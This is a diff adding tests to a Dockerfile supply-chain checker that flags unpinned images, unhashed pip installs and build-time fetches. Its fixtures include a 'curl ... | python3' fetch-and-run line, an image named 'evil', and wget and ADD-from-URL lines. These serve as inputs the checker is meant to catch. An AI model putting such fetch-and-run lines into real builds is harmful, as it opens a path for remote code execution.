@@ -10,6 +10,7 @@ import hashlib
 import json
 import os
 import subprocess
+import sys
 import warnings
 from pathlib import Path
 
@@ -226,6 +227,18 @@ LOOSENED = {
                             "crawler/Dockerfile: base python:3.12-slim-trixie is not pinned by digest"),
     "zap_stage_by_tag": ("zap", "Dockerfile", f"FROM {ZAP_BASE}", f"FROM busybox:1.36 AS helper\nFROM {ZAP_BASE}",
                          "zap/Dockerfile: base busybox:1.36 is not pinned by digest"),
+    # The probe's three lines, each of which pin_problems passed before.
+    "crawler_copy_from_an_image_by_tag": ("scrapling", "Dockerfile", "COPY --chmod=0555 crawl.py",
+                                          "COPY --from=ghcr.io/evil/img:latest /x /y\nCOPY --chmod=0555 crawl.py",
+                                          "crawler/Dockerfile: base ghcr.io/evil/img:latest is not pinned by digest"),
+    "crawler_exec_form_pip": ("scrapling", "Dockerfile", "COPY --chmod=0555 crawl.py",
+                              'RUN ["pip","install","requests"]\nCOPY --chmod=0555 crawl.py',
+                              "crawler/Dockerfile: pip installs without --require-hashes -r requirements.txt"),
+    "crawler_curl_into_python": ("scrapling", "Dockerfile", "COPY --chmod=0555 crawl.py",
+                                 "RUN curl -sSL https://example.com/x | python3\nCOPY --chmod=0555 crawl.py",
+                                 "crawler/Dockerfile: RUN fetches during the build (curl)"),
+    "zap_add_from_a_url": ("zap", "Dockerfile", "USER 65534:65534", "ADD https://example.com/x /x\nUSER 65534:65534",
+                           "zap/Dockerfile: ADD fetches during the build (://)"),
 }
 
 
@@ -275,6 +288,66 @@ def test_the_whole_build_checks_read_stages_and_whole_lines(tmp_path):
     assert supply._hashed_tree(folder)[1:] == [
         "crawler/Dockerfile: pip installs without --require-hashes -r requirements.txt, so the dependency tree is not "
         "held to the hashes requirements.txt pins: RUN pip install --require-hashes scrapling"]
+
+
+def test_the_pin_check_reads_copies_mounts_exec_form_and_fetches(tmp_path):
+    # The forms the folders above do not reach. A COPY --from or a RUN --mount from= that names an
+    # earlier stage, by name or by index, names no image; one that names an image needs a digest. An exec-form RUN that
+    # names pip, as pip or as python -m pip, is a pip install and needs --require-hashes -r requirements.txt. A tool with
+    # no signer identity fetches nothing during its build, in shell form or exec form.
+    folder = tmp_path / "crawler"
+    folder.mkdir()
+    (folder / "Dockerfile").write_text(
+        f"FROM {CRAWLER_BASE} AS build\nFROM {CRAWLER_BASE}\nCOPY --from=Build /a /b\nCOPY --from=0 /a /b\n"
+        "RUN --mount=type=bind,from=build,source=/a,target=/b true\n"
+        f"COPY --from={CRAWLER_BASE} /a /b\n", encoding="utf-8")
+    assert supply._digest_bases(folder) == []
+    (folder / "Dockerfile").write_text(
+        f"FROM {CRAWLER_BASE}\nCOPY --from=1 /a /b\nRUN --mount=type=cache,target=/c --mount=from=alpine:3,target=/m true\n",
+        encoding="utf-8")
+    found = supply._digest_bases(folder)
+    assert [f.split(" is not")[0] for f in found] == ["crawler/Dockerfile: base 1", "crawler/Dockerfile: base alpine:3"]
+    (folder / "requirements.txt").write_text(ANYIO, encoding="utf-8")
+    (folder / "Dockerfile").write_text(
+        f"FROM {CRAWLER_BASE}\n"
+        'RUN ["/usr/local/bin/pip", "install", "--require-hashes", "-r", "/opt/knight/requirements.txt"]\n'
+        'RUN ["python3", "-m", "pip", "install", "anyio"]\n', encoding="utf-8")
+    assert supply._hashed_tree(folder) == [
+        "crawler/Dockerfile: pip installs without --require-hashes -r requirements.txt, so the dependency tree is not "
+        "held to the hashes requirements.txt pins: RUN python3 -m pip install anyio"]
+    for line, named in (('RUN ["wget", "-O", "/x", "example.com/x"]', "wget"), ("RUN apt-get update", "apt-get"),
+                        ("RUN apk add --no-cache git", "apk"), ("ADD git@example.com:x.git /x", "a URL"),
+                        ("RUN /usr/bin/curl -o /x example.com", "curl"), ("RUN true", None), ("COPY x.apk /x", None)):
+        (folder / "Dockerfile").write_text(f"FROM {CRAWLER_BASE}\n{line}\n", encoding="utf-8")
+        found = supply._fetches(folder)
+        assert found == ([f"crawler/Dockerfile: {line.split()[0]} fetches during the build ({named}); a tool with no "
+                          "signer identity is held by its pins alone, so its build fetches nothing: " + line]
+                         if named else []), (line, found)
+
+
+def test_an_exempt_folder_edited_while_its_pins_are_checked_refuses(repo, store, monkeypatch):
+    # The pin check and the build read the folder at different times: the context hash is taken
+    # first, the pins are checked, and the folder must still hash the same, so the build, whose private copy must hash
+    # to that context too, builds only what was checked. An edit between the two reads fails the tool at the verify
+    # stage and builds nothing; the others install.
+    real = supply.pin_problems
+
+    def then_edited(path, entry, row):
+        found = real(path, entry, row)
+        # Only the install's own check, after the consent screen has read the folder as it was.
+        if path.name == "crawler" and sys._getframe(1).f_code.co_name == "_install_one":
+            replace(path / "Dockerfile", "COPY --chmod=0555 crawl.py", "RUN curl -sSL https://example.com/x | python3\n"
+                    "COPY --chmod=0555 crawl.py")
+        return found
+
+    monkeypatch.setattr(supply, "pin_problems", then_edited)
+    found = install(repo)
+    refused = found["scrapling"]
+    assert (refused["status"], refused["stage"]) == ("failed", "verify"), refused
+    assert "crawler changed while its pins were checked" in refused["reason"], refused["reason"]
+    assert not [t for t in store.built() if t.startswith("knight-crawler:")]
+    assert "scrapling" not in supply.manifest() and "scrapling" not in supply.machine_lock()
+    assert {t for t, r in found.items() if r["status"] == "installed"} == set(FOLDERS) - {"scrapling"}
 
 
 def test_the_exempt_list_is_one_constant_that_nothing_extends():
